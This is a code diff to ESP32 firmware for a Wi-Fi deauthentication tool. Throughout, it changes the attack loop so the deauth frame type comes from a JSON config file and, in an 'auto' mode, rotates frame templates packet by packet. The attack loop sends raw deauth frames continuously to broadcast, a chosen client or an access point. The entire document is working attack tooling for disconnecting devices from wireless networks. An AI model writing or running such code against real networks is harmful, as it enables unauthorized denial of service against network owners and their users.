@@ -15,9 +15,11 @@
 
 #include "wifi_deauther.h"
 
+#include <stdlib.h>
 #include <stdatomic.h>
 #include <string.h>
 
+#include "cJSON.h"
 #include "esp_heap_caps.h"
 #include "esp_log.h"
 #include "esp_wifi.h"
@@ -27,6 +29,8 @@
 #include "sys_prio.h"
 
 #include "led_control.h"
+#include "storage_assets.h"
+#include "wifi_service.h"
 
 static const char *TAG = "WIFI_DEAUTHER";
 
@@ -69,6 +73,9 @@ static uint8_t s_target_client[MAC_LEN];
 
 static SemaphoreHandle_t get_deauth_mutex(void);
 static const uint8_t *get_deauth_frame_template(wifi_deauther_frame_type_t type);
+static wifi_deauther_frame_type_t get_configured_frame_type(void);
+static wifi_deauther_frame_type_t
+resolve_deauth_frame_type(wifi_deauther_frame_type_t configured_type, uint32_t packet_index);
 static void deauth_task(void *pvParameters);
 
 static SemaphoreHandle_t get_deauth_mutex(void) {
@@ -91,7 +98,8 @@ esp_err_t wifi_deauther_send_capture_frame(const uint8_t *bssid, uint8_t channel
   if (current_channel != channel || s_is_running)
     return ESP_ERR_INVALID_STATE;
   uint8_t frame[DEAUTH_FRAME_LEN];
-  memcpy(frame, DEAUTH_FRAME_INACTIVITY, sizeof(frame));
+  wifi_deauther_frame_type_t type = resolve_deauth_frame_type(get_configured_frame_type(), 0);
+  memcpy(frame, get_deauth_frame_template(type), sizeof(frame));
   memcpy(frame + DEAUTH_SOURCE_OFFSET, bssid, BSSID_LEN);
   memcpy(frame + DEAUTH_BSSID_OFFSET, bssid, BSSID_LEN);
   return esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
@@ -105,7 +113,9 @@ void wifi_deauther_send_raw_frame(const uint8_t *frame_buffer, int size) {
 
 void wifi_deauther_send_deauth_frame(const wifi_ap_record_t *ap_record,
                                      wifi_deauther_frame_type_t type) {
-  const uint8_t *frame_template = get_deauth_frame_template(type);
+  (void)type;
+  const uint8_t *frame_template =
+      get_deauth_frame_template(resolve_deauth_frame_type(get_configured_frame_type(), 0));
   uint8_t deauth_frame[DEAUTH_FRAME_LEN];
   memcpy(deauth_frame, frame_template, DEAUTH_FRAME_LEN);
 
@@ -119,7 +129,9 @@ void wifi_deauther_send_deauth_frame(const wifi_ap_record_t *ap_record,
 
 void wifi_deauther_send_broadcast_deauth(const wifi_ap_record_t *ap_record,
                                          wifi_deauther_frame_type_t type) {
-  const uint8_t *frame_template = get_deauth_frame_template(type);
+  (void)type;
+  const uint8_t *frame_template =
+      get_deauth_frame_template(resolve_deauth_frame_type(get_configured_frame_type(), 0));
   uint8_t deauth_frame[DEAUTH_FRAME_LEN];
   memcpy(deauth_frame, frame_template, DEAUTH_FRAME_LEN);
 
@@ -197,7 +209,8 @@ bool wifi_deauther_start(const wifi_ap_record_t *ap_record,
   }
 
   memcpy(&s_target_ap, ap_record, sizeof(wifi_ap_record_t));
-  s_type = type;
+  (void)type;
+  s_type = get_configured_frame_type();
   s_is_broadcast = is_broadcast;
   s_has_client = false;
 
@@ -240,7 +253,8 @@ bool wifi_deauther_start_targeted(const wifi_ap_record_t *ap_record,
 
   memcpy(&s_target_ap, ap_record, sizeof(wifi_ap_record_t));
   memcpy(s_target_client, client_mac, sizeof(s_target_client));
-  s_type = type;
+  (void)type;
+  s_type = get_configured_frame_type();
   s_is_broadcast = false;
   s_has_client = true;
   atomic_store(&s_task_alive, true);
@@ -309,26 +323,38 @@ static const uint8_t *get_deauth_frame_template(wifi_deauther_frame_type_t type)
   }
 }
 
+static wifi_deauther_frame_type_t get_configured_frame_type(void) {
+  size_t size = 0;
+  uint8_t *buffer = storage_assets_load_file(WIFI_AP_CONFIG_FILE, &size);
+  if (buffer == NULL)
+    return WIFI_DEAUTHER_TYPE_AUTO;
+
+  wifi_deauther_frame_type_t type = WIFI_DEAUTHER_TYPE_AUTO;
+  cJSON *root = cJSON_ParseWithLength((const char *)buffer, size);
+  if (root != NULL) {
+    cJSON *value = cJSON_GetObjectItemCaseSensitive(root, "deauth_type");
+    if (cJSON_IsNumber(value) && value->valueint >= 0 && value->valueint < WIFI_DEAUTHER_TYPE_COUNT)
+      type = (wifi_deauther_frame_type_t)value->valueint;
+    cJSON_Delete(root);
+  }
+  free(buffer);
+  return type;
+}
+
+static wifi_deauther_frame_type_t
+resolve_deauth_frame_type(wifi_deauther_frame_type_t configured_type, uint32_t packet_index) {
+  if (configured_type != WIFI_DEAUTHER_TYPE_AUTO)
+    return configured_type;
+  return (wifi_deauther_frame_type_t)(packet_index % WIFI_DEAUTHER_TYPE_AUTO);
+}
+
 static void deauth_task(void *pvParameters) {
   (void)pvParameters;
   ESP_LOGI(TAG, "Deauther Task Started");
   led_blink_green();
 
-  const uint8_t *frame_template = get_deauth_frame_template(s_type);
   uint8_t frame[DEAUTH_FRAME_LEN];
-  memcpy(frame, frame_template, DEAUTH_FRAME_LEN);
-
-  if (s_is_broadcast) {
-    memset(&frame[4], 0xFF, BSSID_LEN);
-  } else {
-    if (s_has_client) {
-      memcpy(&frame[4], s_target_client, MAC_LEN);
-    } else {
-      memcpy(&frame[4], s_target_ap.bssid, BSSID_LEN);
-    }
-  }
-  memcpy(&frame[10], s_target_ap.bssid, BSSID_LEN);
-  memcpy(&frame[16], s_target_ap.bssid, BSSID_LEN);
+  uint32_t packet_index = 0;
 
   esp_err_t channel_error = esp_wifi_set_channel(s_target_ap.primary, WIFI_SECOND_CHAN_NONE);
   if (channel_error != ESP_OK) {
@@ -340,6 +366,18 @@ static void deauth_task(void *pvParameters) {
   }
 
   while (atomic_load(&s_is_running)) {
+    const wifi_deauther_frame_type_t packet_type = resolve_deauth_frame_type(s_type, packet_index);
+    memcpy(frame, get_deauth_frame_template(packet_type), DEAUTH_FRAME_LEN);
+    if (s_is_broadcast) {
+      memset(&frame[4], 0xFF, BSSID_LEN);
+    } else if (s_has_client) {
+      memcpy(&frame[4], s_target_client, MAC_LEN);
+    } else {
+      memcpy(&frame[4], s_target_ap.bssid, BSSID_LEN);
+    }
+    memcpy(&frame[10], s_target_ap.bssid, BSSID_LEN);
+    memcpy(&frame[16], s_target_ap.bssid, BSSID_LEN);
+
     wifi_second_chan_t second;
     uint8_t current_channel = 0;
     esp_err_t channel_read_error = esp_wifi_get_channel(&current_channel, &second);
@@ -359,6 +397,7 @@ static void deauth_task(void *pvParameters) {
     }
 
     wifi_deauther_send_raw_frame(frame, DEAUTH_FRAME_LEN);
+    packet_index++;
     vTaskDelay(pdMS_TO_TICKS(DEAUTHER_DELAY_MS));
   }
 
